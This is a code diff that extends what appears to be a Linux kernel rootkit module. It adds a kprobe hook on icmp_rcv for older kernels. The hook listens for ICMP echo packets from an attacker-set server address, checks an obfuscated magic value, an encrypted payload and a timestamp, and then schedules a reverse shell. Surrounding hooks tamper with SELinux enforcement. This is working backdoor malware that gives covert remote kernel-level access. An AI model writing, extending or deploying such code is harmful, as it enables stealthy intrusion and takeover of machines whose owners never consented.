@@ -322,10 +322,84 @@ static struct ftrace_hook hooks[] = {
     HOOK("sel_write_enforce", hook_sel_write_enforce, &orig_sel_write_enforce),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/*
+ * kprobe backend (P6/F6): icmp_rcv — raw kernel function (not syscall).
+ * regs->di = struct sk_buff *skb (first arg, x86-64 SysV ABI).
+ * Runs in INT3 from softirq context; GFP_ATOMIC + schedule_work + 
+ * ktime_get_real_seconds (seqcount-read, no sleep) are all safe.
+ * sel_read/write_enforce omitted: they use copy_to/from_user which
+ * risks might_sleep in INT3 context. return 0 = passthrough.
+ */
+static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
+{
+    struct sk_buff *skb = (struct sk_buff *)regs->di;
+    struct iphdr *iph;
+    struct icmphdr *icmph;
+    u32 trigger_ip;
+    struct revshell_work *rw;
+
+    if (!skb)
+        goto out;
+
+    iph = ip_hdr(skb);
+    if (!iph || iph->protocol != IPPROTO_ICMP)
+        goto out;
+
+    icmph = icmp_hdr(skb);
+    if (!icmph)
+        goto out;
+
+    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL))
+        goto out;
+
+    if (iph->saddr == trigger_ip &&
+        icmph->type == ICMP_ECHO &&
+        ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
+        ntohs(icmph->un.echo.sequence) <  ICMP_MAGIC_SEQ + TRIGGER_SEQ_WINDOW) {
+
+        u8 *payload = (u8 *)(icmph + 1);
+        unsigned int payload_len = skb_end_pointer(skb) - payload;
+
+        if (payload_len >= 24) {
+            u8 pt[12];
+            u32 ts;
+            u64 now = ktime_get_real_seconds();
+            u8 magic[ICMP_MAGIC_PAYLOAD_LEN];
+            static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] =
+                ICMP_MAGIC_PAYLOAD_ENC;
+            int mi;
+            for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++)
+                magic[mi] = magic_enc[mi] ^ 0x5A;
+
+            memcpy(pt, payload + 12, 12);
+            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload);
+
+            if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
+                int i;
+                ts = 0;
+                for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
+                if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
+                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) != 0)
+                        goto out;
+                    rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
+                    if (rw) {
+                        INIT_WORK(&rw->work, spawn_revshell);
+                        schedule_work(&rw->work);
+                    } else {
+                        atomic_set(&trigger_inflight, 0);
+                    }
+                }
+            }
+        }
+    }
+
+out:
+    return 0;   /* kprobe: passthrough — original icmp_rcv runs */
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("icmp_rcv", hook_icmp_rcv_kp, NULL),
+};
 #endif
 
 notrace int hiding_icmp_init(void)
@@ -339,7 +413,11 @@ notrace int hiding_icmp_init(void)
     if (addr)
         selinux_state_ptr = (void *)addr;
     
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+#else
+    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+#endif
 }
 
 notrace void hiding_icmp_exit(void)
